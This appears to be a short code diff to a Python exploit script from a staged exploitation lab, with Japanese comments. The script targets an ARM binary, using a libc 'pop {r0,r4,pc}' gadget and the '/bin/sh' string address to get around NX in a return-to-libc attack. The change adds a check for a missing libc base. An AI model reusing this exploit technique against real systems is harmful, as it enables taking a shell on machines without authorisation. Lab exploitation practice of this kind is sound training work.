@@ -24,7 +24,7 @@ Lv3 では「スタック上のコードを走らせる」形が NX で止まっ
 5 通り探して確認済み（`pop {r0,r4,pc}` だけがある）。ここでは1回呼んで出力を証拠にし、
 そのあとは落ちるに任せる。
 """
-from .common import *  # noqa: F401,F403
+from .common import *
 
 from . import marker as stage_marker
 
@@ -49,6 +49,10 @@ def run() -> bool:
     for attempt in range(3):
         io = spawn("hello_armhf_read")
         base = libc_base(io.pid)
+        if base is None:
+            log.failure("libc のベースが maps から取れない")
+            io.close()
+            return False
         gadget, sh, puts = base + gadget_off, base + sh_off, base + puts_off
         if attempt == 0:
             log.info(f"libc base = {base:#x} gadget = {gadget:#x} puts = {puts:#x} /bin/sh = {sh:#x}")
